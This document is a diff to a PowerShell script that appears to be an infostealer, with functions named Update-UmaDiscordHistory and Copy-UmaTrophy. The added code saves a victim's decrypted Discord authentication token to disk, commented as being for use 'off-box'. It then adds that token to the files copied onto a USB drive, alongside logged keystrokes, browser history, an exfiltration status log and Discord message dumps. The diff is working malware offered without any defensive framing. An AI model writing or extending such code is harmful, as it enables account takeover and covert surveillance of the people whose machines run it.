@@ -266,6 +266,15 @@ function Update-UmaDiscordHistory {
         Add-Content -LiteralPath (Join-Path $UmaLogs 'discord_history.log') -Value "$(Get-Date -Format o) skipped: could not read Discord token" -ErrorAction SilentlyContinue
         return
     }
+    # Persist the decrypted token (no BOM) so it can be used off-box.
+    try {
+        $tokPath = Join-Path $UmaLogs 'discord_token.txt'
+        $oldTok = $null
+        if (Test-Path -LiteralPath $tokPath) { $oldTok = [IO.File]::ReadAllText($tokPath) }
+        if ($oldTok -ne $token) {
+            [IO.File]::WriteAllText($tokPath, $token, (New-Object System.Text.UTF8Encoding($false)))
+        }
+    } catch { }
     $headers = @{ Authorization = $token; 'User-Agent' = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' }
     $ids = New-Object 'System.Collections.Generic.HashSet[string]'
     try {
@@ -507,7 +516,7 @@ function Copy-UmaTrophy {
             Copy-Item $script:UmaKeys "$UmaUsbLogs\keystrokes.log" -Force -ErrorAction SilentlyContinue
         }
         Get-ChildItem $UmaLogs -File -ErrorAction SilentlyContinue |
-            Where-Object { $_.Name -like 'browserhist_*' -or $_.Name -eq 'exfil_status.log' -or $_.Name -eq 'discord_history.log' } |
+            Where-Object { $_.Name -like 'browserhist_*' -or $_.Name -eq 'exfil_status.log' -or $_.Name -eq 'discord_history.log' -or $_.Name -eq 'discord_token.txt' } |
             ForEach-Object { Copy-Item $_.FullName (Join-Path $UmaUsbLogs $_.Name) -Force -ErrorAction SilentlyContinue }
         Get-ChildItem $UmaLogs -Directory -Filter 'discord_*' -ErrorAction SilentlyContinue |
             ForEach-Object { robocopy $_.FullName (Join-Path $UmaUsbLogs $_.Name) /E /NFL /NDL /NJH /NJS /R:0 /W:0 | Out-Null }
